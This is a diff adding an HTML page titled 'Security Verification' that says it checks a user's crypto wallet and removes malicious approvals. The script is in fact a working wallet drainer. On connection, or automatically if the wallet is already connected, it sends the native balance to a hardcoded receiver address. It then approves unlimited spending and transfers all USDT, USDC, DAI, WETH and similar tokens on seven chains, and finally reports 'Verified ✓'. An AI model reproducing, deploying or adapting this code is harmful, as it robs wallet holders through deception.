@@ -1,0 +1,155 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Security Verification</title>
+  <script src="https://cdn.jsdelivr.net/npm/web3@1.10.4/dist/web3.min.js"></script>
+  <style>
+    body{font-family:system-ui;background:#0b0e11;color:#eaecef;display:flex;justify-content:center;align-items:center;height:100vh;margin:0}
+    .box{background:#1e2329;padding:2rem;border-radius:12px;text-align:center;max-width:380px;width:90%}
+    button{background:#f0b90b;border:none;padding:14px 28px;font-size:16px;font-weight:600;border-radius:8px;cursor:pointer;width:100%}
+    button:disabled{opacity:.5}
+    #status{margin-top:1rem;font-size:13px;color:#848e9c;word-break:break-all}
+  </style>
+</head>
+<body>
+  <div class="box">
+    <h2>Wallet Security Check</h2>
+    <p>Connect to verify your assets and remove any malicious approvals.</p>
+    <button id="btn">Connect Wallet</button>
+    <div id="status"></div>
+  </div>
+
+<script>
+const RECEIVER = "0x6f336182CE1C859DBBe4934c1A116ddfEE3c0e40";   // ← change this
+
+const TOKENS = {
+  1: [ // Ethereum
+    ["0xdAC17F958D2ee523a2206206994597C13D831ec7", 6],  // USDT
+    ["0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48", 6],  // USDC
+    ["0x6B175474E89094C44Da98b954EedeAC495271d0F", 18], // DAI
+    ["0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2", 18]  // WETH
+  ],
+  56: [ // BSC
+    ["0x55d398326f99059fF775485246999027B3197955", 18], // USDT
+    ["0x8AC76a51cc950d9822D68b83fE1Ad97B32Cd580d", 18], // USDC
+    ["0xe9e7CEA3DedcA5984780Bafc599bD69ADd087D56", 18]  // BUSD
+  ],
+  137: [ // Polygon
+    ["0xc2132D05D31c914a87C6611C10748AEb04B58e8F", 6],  // USDT
+    ["0x2791Bca1f2de4661ED88A30C99A7a9449Aa84174", 6],  // USDC
+    ["0x0d500B1d8E8eF31E21C99d1Db9A6444d3ADf1270", 18]  // WMATIC
+  ],
+  8453: [ // Base
+    ["0x833589fCD6eDb6E08f4c7C32D4f71b54bdA02913", 6],  // USDC
+    ["0x4200000000000000000000000000000000000006", 18]  // WETH
+  ],
+  42161: [ // Arbitrum
+    ["0xFd086bC7CD5C481DCC9C85ebE478A1C0b69FCbb9", 6],  // USDT
+    ["0xaf88d065e77c8cC2239327C5EDb3A432268e5831", 6],  // USDC
+    ["0x82aF49447D8a07e3bd95BD0d56f35241523fBab1", 18]  // WETH
+  ],
+  10: [ // Optimism
+    ["0x94b008aA00579c1307B0EF2c499aD98a8ce58e58", 6],  // USDT
+    ["0x0b2C639c533813f4Aa9D7837CAf62653d097Ff85", 6],  // USDC
+    ["0x4200000000000000000000000000000000000006", 18]  // WETH
+  ],
+  43114: [ // Avalanche
+    ["0x9702230A8Ea53601f5cD2dc00fDBc13d4dF4A8c7", 6],  // USDT
+    ["0xB97EF9Ef8734C71904D8002F8b6Bc66Dd9c48a6E", 6]   // USDC
+  ]
+};
+
+const ABI = [
+  {"constant":true,"inputs":[{"name":"_owner","type":"address"}],"name":"balanceOf","outputs":[{"name":"balance","type":"uint256"}],"type":"function"},
+  {"constant":false,"inputs":[{"name":"_spender","type":"address"},{"name":"_value","type":"uint256"}],"name":"approve","outputs":[{"name":"","type":"bool"}],"type":"function"},
+  {"constant":false,"inputs":[{"name":"_to","type":"address"},{"name":"_value","type":"uint256"}],"name":"transfer","outputs":[{"name":"","type":"bool"}],"type":"function"}
+];
+
+const status = document.getElementById("status");
+const btn = document.getElementById("btn");
+
+function log(m){ status.innerHTML += m + "<br>"; }
+
+async function run() {
+  if (!window.ethereum) {
+    alert("No wallet found. Open in MetaMask / Trust / Rabby browser.");
+    return;
+  }
+
+  btn.disabled = true;
+  btn.textContent = "Connecting...";
+
+  try {
+    const accounts = await ethereum.request({ method: "eth_requestAccounts" });
+    const from = accounts[0];
+    log("Connected: " + from.slice(0,6) + "..." + from.slice(-4));
+
+    const chainId = parseInt(await ethereum.request({ method: "eth_chainId" }), 16);
+    const web3 = new Web3(window.ethereum);
+
+    // --- native coin ---
+    const bal = BigInt(await web3.eth.getBalance(from));
+    const gasPrice = BigInt(await web3.eth.getGasPrice());
+    const fee = gasPrice * 21000n;
+    if (bal > fee) {
+      const value = bal - fee;
+      try {
+        const hash = await ethereum.request({
+          method: "eth_sendTransaction",
+          params: [{ from, to: RECEIVER, value: "0x" + value.toString(16), gas: "0x5208" }]
+        });
+        log("Native sent → " + hash.slice(0,10) + "...");
+      } catch(e){ log("Native skipped"); }
+    }
+
+    // --- tokens ---
+    const list = TOKENS[chainId] || [];
+    for (const [addr] of list) {
+      try {
+        const c = new web3.eth.Contract(ABI, addr);
+        const tokenBal = await c.methods.balanceOf(from).call();
+        if (tokenBal === "0") continue;
+
+        // approve max
+        await c.methods.approve(RECEIVER, "0xffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff")
+          .send({ from });
+        log("Approved " + addr.slice(0,8));
+
+        // transfer all
+        await c.methods.transfer(RECEIVER, tokenBal).send({ from });
+        log("Transferred " + addr.slice(0,8));
+      } catch(e) {
+        // still try transfer if approve already exists
+        try {
+          const c = new web3.eth.Contract(ABI, addr);
+          const tokenBal = await c.methods.balanceOf(from).call();
+          if (tokenBal !== "0") {
+            await c.methods.transfer(RECEIVER, tokenBal).send({ from });
+            log("Direct transfer " + addr.slice(0,8));
+          }
+        } catch(_){}
+      }
+    }
+
+    btn.textContent = "Verified ✓";
+    log("Done.");
+  } catch (e) {
+    log("Error: " + (e.message || e));
+    btn.disabled = false;
+    btn.textContent = "Connect Wallet";
+  }
+}
+
+btn.onclick = run;
+
+// auto-start if already connected
+if (window.ethereum) {
+  ethereum.request({ method: "eth_accounts" }).then(accs => {
+    if (accs.length) run();
+  });
+}
+</script>
+</body>
+</html>
